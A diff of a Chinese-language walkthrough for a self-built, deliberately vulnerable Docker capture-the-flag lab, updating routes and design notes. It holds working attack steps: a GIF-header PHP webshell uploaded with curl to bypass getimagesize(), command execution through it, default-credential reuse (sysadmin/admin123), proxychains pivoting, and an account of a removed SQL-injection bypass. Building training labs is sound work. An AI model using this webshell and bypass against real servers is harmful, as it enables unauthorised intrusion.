@@ -37,7 +37,7 @@
 - `archive` 完全不映射 port 到宿主機，只能從 `relay` 所在的 internal network 抵達 — 必須真的建立 pivot。
 - 部署指令：`./start.sh`，或手動 `docker build -t black-archive-base:latest ./lab/base/ && docker compose up -d --build`。
 - 本文件裡的指令都是在「攻擊機跟受害機是同一台」或「用 docker host 的 LAN IP」兩種情境下都能用，把 `TARGET` 換成你打靶時實際用的 IP 即可（這次部署測試時是 `192.168.3.134` / `192.168.52.135`，視你的網卡而定）。
-- **中文版**：`docker-compose.zh.yml` 用同一套 Dockerfile/程式碼，只是帶 `--build-arg LANG=zh`，跑在不同 port（`18080`/`18025`）跟不同的 network/container 名稱，可以跟英文版同時存在。玩家看到的網站文字、notes、webmail、CAIRN 六份文件、SMB 分享裡的文件、最終的 `cairn_disposition_review.txt` 全部翻成中文，但漏洞機制、帳密、案件編號、`transfer_ref`、SSH key 完全不變——中文版就只是換了一層皮的同一個 lab，不是另一個獨立維護的版本。實作方式是把每個 app 裡原本寫死的英文字串抽成 `content_en.*`/`content_zh.*`（PHP/Python/JS 各一份），Dockerfile 在建置時期依 `ARG LANG` 選一份複製成 `content.*`，程式邏輯本身完全不判斷語言；notes/SMB 分享/根目錄文件這類純文字檔案則是整個資料夾複製一份 `-zh` 版本，同樣在建置時期選擇要用哪一份。`smb.conf`、`sync.conf`/`audit_note.txt` 的 credential 相關行、以及兩份 PDF 掃描件（`acquisition_directive_scan.pdf`、`disposition_order_2547-014.pdf`）目前沒有中文版——PDF 視覺掃描件重做的效益太低（內容跟已翻譯的 `.txt`/record 101 重複），先跳過。實際逐頁檢查畫面時抓到兩個真的 bug，都已修好：首頁的 Webmail 快速連結原本寫死 `:8025`，中文版（host port 是 `18025`）會連錯，改成讀 `WEBMAIL_PORT` 環境變數（frontier Dockerfile 預設 `8025`，`docker-compose.zh.yml` 覆寫成 `18025`）；而這個環境變數一開始傳不進 PHP，是因為 php-fpm 預設 `clear_env=yes` 會清掉 worker 的環境變數，改成 `clear_env=no` 才生效。CAIRN 六份文件的標題（`<title>` 跟 dashboard 索引列表）第一輪只翻了內文忘了翻標題，後來也補上了。
+- **中文版**：`docker-compose.zh.yml` 用同一套 Dockerfile/程式碼，只是帶 `--build-arg LANG=zh`，跑在不同 port（`18080`/`18025`）跟不同的 network/container 名稱，可以跟英文版同時存在。玩家看到的網站文字、notes、webmail、CAIRN 六份文件、SMB 分享裡的文件、最終的 `cairn_disposition_review.txt` 全部翻成中文，但漏洞機制、帳密、案件編號、`transfer_ref`、SSH key 完全不變——中文版就只是換了一層皮的同一個 lab，不是另一個獨立維護的版本。實作方式是把每個 app 裡原本寫死的英文字串抽成 `content_en.*`/`content_zh.*`（ROSTER 是 `content/en.php`/`content/zh.php`，webmail/CAIRN 是 Python，LEDGER API 是 JS），Dockerfile 在建置時期依 `ARG LANG` 選一份複製成 `content.*`，程式邏輯本身完全不判斷語言；notes/SMB 分享/根目錄文件這類純文字檔案則是整個資料夾複製一份 `-zh` 版本，同樣在建置時期選擇要用哪一份。`smb.conf`、`sync.conf`/`audit_note.txt` 的 credential 相關行、以及兩份 PDF 掃描件（`acquisition_directive_scan.pdf`、`disposition_order_2547-014.pdf`）目前沒有中文版——PDF 視覺掃描件重做的效益太低（內容跟已翻譯的 `.txt`/record 101 重複），先跳過。實際逐頁檢查畫面時抓到兩個真的 bug，都已修好：首頁的 Webmail 快速連結原本寫死 `:8025`，中文版（host port 是 `18025`）會連錯，改成讀 `WEBMAIL_PORT` 環境變數（frontier Dockerfile 預設 `8025`，`docker-compose.zh.yml` 覆寫成 `18025`）；而這個環境變數一開始傳不進 PHP，是因為 php-fpm 預設 `clear_env=yes` 會清掉 worker 的環境變數，改成 `clear_env=no` 才生效。CAIRN 六份文件的標題（`<title>` 跟 dashboard 索引列表）第一輪只翻了內文忘了翻標題，後來也補上了。
 
 ---
 
@@ -65,7 +65,7 @@
 nmap -sC -sV -p- TARGET
 # TARGET 是 docker host 的 IP。只有 frontier 對外映射 port：
 # 預期：8080/tcp http (nginx，容器內部是 80，host 映射成 8080)、
-#      8025/tcp http (Python BaseHTTPServer, webmail)
+#      8025/tcp http (gunicorn, webmail)
 # relay 跟 archive 都沒有映射任何 host port，這次掃描完全看不到它們 —
 # 這正是重點：從攻擊機的視角，一開始只有一台 server、兩個 port，
 # 「這裡還有別的host」是要靠攻破 frontier 之後才會發現的事，不是掃描就送出來的。
@@ -74,9 +74,9 @@ nmap -sC -sV -p- TARGET
 
 ### 2.2 用 LONGSHORE 給的名字做真正的 recon（不是裝飾用頁面）
 ```bash
-curl "http://TARGET:8080/?page=search&q=Okafor"
-curl "http://TARGET:8080/?page=search&q=Wren"
-curl "http://TARGET:8080/?page=search&q=Farrow"
+curl "http://TARGET:8080/cases?q=Okafor"
+curl "http://TARGET:8080/cases?q=Wren"
+curl "http://TARGET:8080/cases?q=Farrow"
 ```
 三筆都查得到，回傳真的案件卡（含案件卡圖片、`case_ref`）：
 - Eli Okafor — Eridanus II — `OCPA-R4-11902` — Case Closed, Deceased (age 6)
@@ -87,20 +87,20 @@ curl "http://TARGET:8080/?page=search&q=Farrow"
 
 **這一輪新增**：LONGSHORE 給的這 3 筆案件卡（搜尋結果列表跟詳細頁都有）現在多一個 `Internal transfer ref:` 欄位（`SPINDLE-7-0119` / `-0142` / `-0087`），其他 4 筆對照組完全沒有這個欄位。玩家不需要先去翻 Support Tickets 才知道「有異常」——只要查過這 3 個名字，自己就會在案件卡上看到一個其他案件都沒有的欄位，這是玩家自己觀察到的第一手異常，不是被 T. Reyes 的工單告知的。todo.txt（見 2.4 節）現在講的是同一件事的精確版本：「這 3 筆是整個索引裡唯一這欄還有值的已結案案件」，用來確認玩家自己看到的東西不是巧合，而不是第一次告知這個事實。
 
-`?q=` 原本有 reflected XSS，`?page=ping` 原本有 command injection，`?page=notes&file=` 原本有 path traversal——這三個都跟 upload 一樣能拿到 www-data，屬於「多選一但拿到同一個東西」，第十三輪已經全部修掉，只留 upload 這一條唯一的立足點（理由見原則 7）。`ping` 頁面本身還在（`escapeshellarg()` + hostname 格式驗證，正常能 ping），`notes` 也還在（`basename()` 擋掉 `../` traversal），只是不再是漏洞。
+`?q=` 原本有 reflected XSS，`/diagnostics` 原本有 command injection，`/tickets/<file>` 原本有 path traversal——這三個都跟 upload 一樣能拿到 www-data，屬於「多選一但拿到同一個東西」，第十三輪已經全部修掉，只留 upload 這一條唯一的立足點（理由見原則 7）。`ping` 頁面本身還在（`escapeshellarg()` + hostname 格式驗證，正常能 ping），`notes` 也還在（`basename()` 擋掉 `../` traversal），只是不再是漏洞。
 
 ### 2.3 拿初始立足點（www-data）
 
-`?page=upload`（Case File Intake）的頁面文字這一輪改寫過：現在明講「這是案件結案後唯一還能新增/補正文件的管道」，首頁的系統公告也同步改成一樣的說法。玩家會去碰這個功能，理由是「這 3 筆案件的原始 intake 資料是從哪裡進來的、能不能透過同一個管道拿到更多」，而不是單純「CTF 網站有 upload 就該測」——底層漏洞完全沒變，只是玩家抵達這裡的理由不一樣了。
+`/intake`（Case File Intake）的頁面文字這一輪改寫過：現在明講「這是案件結案後唯一還能新增/補正文件的管道」，首頁的系統公告也同步改成一樣的說法。玩家會去碰這個功能，理由是「這 3 筆案件的原始 intake 資料是從哪裡進來的、能不能透過同一個管道拿到更多」，而不是單純「CTF 網站有 upload 就該測」——底層漏洞完全沒變，只是玩家抵達這裡的理由不一樣了。
 
-**Unrestricted Upload**：`?page=upload` 用 `getimagesize()` 擋掉非圖片檔（todo.txt 標成 SEC-1188 已修），但沒有 extension allowlist、沒有 rename，`.php` 副檔名照樣被 php-fpm 執行。`getimagesize()` 只檢查檔頭結構，不驗證檔案其餘內容 —— 在合法 GIF 檔頭（`GIF89a` + 最小 logical screen descriptor）後面直接接 PHP payload 即可過檢查，且必須手動拼 multipart body（Burp Repeater 或 curl `--data-binary`），不能只是在檔案選擇對話框挑一個 `.php`：
+**Unrestricted Upload**：`/intake` 用 `getimagesize()` 擋掉非圖片檔（todo.txt 標成 SEC-1188 已修），但沒有 extension allowlist、沒有 rename，`.php` 副檔名照樣被 php-fpm 執行——ROSTER 移植到 Symfony 時，nginx 的 `location ~ \.php$` 沿用 v2 純 PHP 版的寫法沒改，所以不只 `index.php`，docroot 底下（含 `uploads/`）任何 `.php` 都會被執行。這是真實世界框架移植時很常見的「app 層換新了、web server 設定還是舊的」問題。`getimagesize()` 只檢查檔頭結構，不驗證檔案其餘內容 —— 在合法 GIF 檔頭（`GIF89a` + 最小 logical screen descriptor）後面直接接 PHP payload 即可過檢查，且必須手動拼 multipart body（Burp Repeater 或 curl `--data-binary`），不能只是在檔案選擇對話框挑一個 `.php`：
 ```bash
 printf 'GIF89a\x01\x00\x01\x00\x80\x00\x00\x00\x00\x00\x00\x00\x00\x00<?php system($_GET["c"]); ?>' > shell.php
-curl -F "file=@shell.php;type=image/gif" "http://TARGET:8080/?page=upload"
+curl -F "file=@shell.php;type=image/gif" "http://TARGET:8080/intake"
 curl "http://TARGET:8080/uploads/shell.php?c=id"
 ```
 
-**這一輪新增，第一次拿到程式碼執行後的即時故事回饋**：`/var/backups/roster/reyes_scratch.txt`——T. Reyes 自己留下、從沒打算被讀到的私人筆記，不在 `notes/` 目錄底下、nginx 沒有服務這個路徑，`?page=notes&file=` 的 `basename()` 限制也構造性地碰不到它（`../` 會被收斂回 `notes/` 目錄內），**只有真的拿到程式碼執行、能讀任意檔案系統路徑之後才碰得到**：
+**這一輪新增，第一次拿到程式碼執行後的即時故事回饋**：`/var/backups/roster/reyes_scratch.txt`——T. Reyes 自己留下、從沒打算被讀到的私人筆記，不在 `notes/` 目錄底下、nginx 沒有服務這個路徑，`/tickets/<file>` 的 `basename()` 限制也構造性地碰不到它（`../` 會被收斂回 `notes/` 目錄內），**只有真的拿到程式碼執行、能讀任意檔案系統路徑之後才碰得到**：
 ```bash
 curl "http://TARGET:8080/uploads/shell.php?c=cat+/var/backups/roster/reyes_scratch.txt"
 ```
@@ -108,25 +108,26 @@ curl "http://TARGET:8080/uploads/shell.php?c=cat+/var/backups/roster/reyes_scrat
 
 ### 2.4 Support Tickets — 建立懷疑 + 找到合法密碼來源
 ```bash
-curl "http://TARGET:8080/?page=notes&file=welcome.txt"
-curl "http://TARGET:8080/?page=notes&file=todo.txt"
+curl "http://TARGET:8080/tickets/welcome.txt"
+curl "http://TARGET:8080/tickets/todo.txt"
 ```
 `welcome.txt` 第一次出現「SPINDLE」這個退役系統代號；`todo.txt` 暗示有案件的 transfer reference 對不起來，但被當成「批次匯入的假影」揭過。
 
 **關鍵一步**：`/notes/` 目錄本身有 autoindex 誤設（真實世界常見的 misconfig），可以列出導覽列沒連結的檔案：
 ```bash
 curl "http://TARGET:8080/notes/"
-curl "http://TARGET:8080/?page=notes&file=credential_rotation_status.txt"
+curl "http://TARGET:8080/tickets/credential_rotation_status.txt"
 ```
 `/notes/` 目錄實際列出 **7 個檔案**，多出來的 4 個（`parking_permit_renewal.txt`、`elevator_status.txt`、`supply_closet_note.txt`、`t_reyes_annual_review_2546.txt`）是純填充內容，跟劇情/漏洞無關——刻意讓這個 autoindex 看起來像真的辦公室共用資料夾裡會有的雜物，不是「一列出來就知道哪個檔案是重點」。`t_reyes_annual_review_2546.txt` 是 T. Reyes 本人的年度考核，純粹強化他既有的抱怨語氣（跟 todo.txt 一致），不帶線索，會掛他的頭像。
 
-`credential_rotation_status.txt` 這份文件現在只回報「terminal/webmail 人員帳號」的輪替狀態，不再一次性倒出四組帳密：`devuser` 已在去年稽核後完成 first-login 輪替（死線索）、`deploy` 已隨舊系統一併停用（死線索），只有 `sysadmin` 還卡在 Security 簽核。這份文件明確寫「機器/服務帳號由 Ops 另外追蹤」——`backup` 帳號完全不在這份清單裡，它的密碼只能靠 3.3 節 relay 的 `service_accounts` 資料表另外找到，兩條發現管道刻意分開，不是同一份文件重複重用。頁面上如果順手看一下 `?page=notes&file=welcome.txt` 旁邊列的其他人員，會看到 T. Reyes 的頭像（`t_reyes.jpg`，真實照片素材）掛在留言旁邊——純粹增加真實感，不帶任何線索。
+`credential_rotation_status.txt` 這份文件現在只回報「terminal/webmail 人員帳號」的輪替狀態，不再一次性倒出四組帳密：`devuser` 已在去年稽核後完成 first-login 輪替（死線索）、`deploy` 已隨舊系統一併停用（死線索），只有 `sysadmin` 還卡在 Security 簽核。這份文件明確寫「機器/服務帳號由 Ops 另外追蹤」——`backup` 帳號完全不在這份清單裡，它的密碼只能靠 3.3 節 relay 的 `service_accounts` 資料表另外找到，兩條發現管道刻意分開，不是同一份文件重複重用。頁面上如果順手看一下 `/tickets/<file>welcome.txt` 旁邊列的其他人員，會看到 T. Reyes 的頭像（`t_reyes.jpg`，真實照片素材）掛在留言旁邊——純粹增加真實感，不帶任何線索。
 
 **這一輪拆開的密碼線索**：`credential_rotation_status.txt` 這一輪不再直接寫出 `sysadmin:admin123` 這組明文帳密，只講「`sysadmin` 從來沒經過 first-login 輪替，還在用 provisioning 範本的預設值（範本目前的預設值可以查新人須知）」；真正的預設值 `admin123` 搬到 `welcome.txt`（2.4 節本來就會讀到）裡，用一句跟任何特定帳號無關的通用政策描述（「每個新開的帳號都還是用同一套 provisioning 範本，直到有人強制輪替」）交代。玩家要自己把「A：範本預設密碼是 admin123」+「B：sysadmin 沒輪替、還在用範本預設值」兩份獨立文件的資訊接起來，才能推出 `sysadmin/admin123`——沒有增加任何猜測/解謎難度（兩份文件都直接讀得到，密碼本身完全沒有變複雜），純粹是把「设计者把鑰匙直接放在一個檔案裡」的感覺，換成「玩家自己做了一步推論」。
 
 ### 2.5 Webmail（8025）— 憑證重用的起點
 ```bash
 curl -X POST http://TARGET:8025/login --data "user=sysadmin&pass=admin123"   # 302 -> /inbox，設 session cookie
+# /inbox 是收件匣列表（寄件者/主旨/摘要），/inbox/<n> 是單封全文
 ```
 webmail 的登入帳號 `sysadmin` 剛好也是 base image 的真實 OS 帳號 — 這是刻意設計的「密碼重用」示範，不是巧合。
 
@@ -347,7 +348,7 @@ proxychains4 curl -i -c cairn_cookies.txt -X POST http://cairn.internal:8080/log
 ```
 （第十三輪移除：這個登入原本還有一條 SQL injection 的替代路徑——`username` 欄位在一次 pentest finding 後被 strip 掉單引號/`--`，但同一條 f-string 組出來的查詢在 `password` 欄位完全沒有動過，換欄位就能繞過去。跟合法帳密拿到的是完全一樣的 session/dashboard，兩條路是純粹的「拿到同一個東西」，已經改成參數化查詢把 SQLi 徹底修掉，只留合法帳密這一條——這條本身就是主線必經，跟 3.3b 節的 credential discovery 直接掛鉤，不是捷徑。）
 
-**`/dashboard`、`/records/*` 現在有真的 session 檢查**（`admin_panel.py` 的 `VALID_SESSIONS`/`has_valid_session`），沒帶登入時拿到的 `cairn_session` cookie 一律 302 回首頁——**一定要用 `-b` 帶上面 `-c` 存下來的 cookie**，不能像沒有這個檢查時那樣直接裸 curl：
+**`/dashboard`、`/records/*` 現在有真的 session 檢查**（`app.py` 的 `login_required`，Flask 簽章 session，簽章金鑰每次啟動隨機產生），沒帶登入時拿到的 `cairn_session` cookie 一律 302 回首頁——**一定要用 `-b` 帶上面 `-c` 存下來的 cookie**，不能像沒有這個檢查時那樣直接裸 curl：
 ```bash
 proxychains4 curl -b cairn_cookies.txt http://cairn.internal:8080/dashboard
 # 列出 [101]~[106] 六份文件
